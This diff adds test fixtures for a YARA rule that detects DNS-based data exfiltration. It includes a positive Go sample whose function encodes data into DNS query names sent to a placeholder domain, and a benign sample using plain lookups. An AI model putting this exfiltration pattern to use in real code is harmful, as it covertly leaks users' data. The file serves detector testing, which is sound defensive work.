@@ -1,0 +1,37 @@
+# Fixtures for YARA rule `threat-network-dns-exfil` (threat-network-dns-exfil.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-network-dns-exfil.go
+    content: |
+      package main
+
+      import "net"
+
+      // Encoded data concatenated into DNS query
+      // names (two concatenations inside the lookup call).
+      func exfil(data []byte) {
+      	label := encode(data) + "." + "ex.example.invalid"
+      	_, _ = net.LookupTXT(label + "." + "ex.example.invalid")
+      }
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-network-dns-exfil.go
+    content: |
+      package main
+
+      import "net"
+
+      // Go benign near-miss: plain resolver usage with a fixed or single-variable
+      // hostname — no data concatenated into the query name.
+      func main() {
+      	_, _ = net.LookupTXT("example.invalid")
+      	addrs, _ := net.LookupHost(host)
+      	_ = addrs
+      }
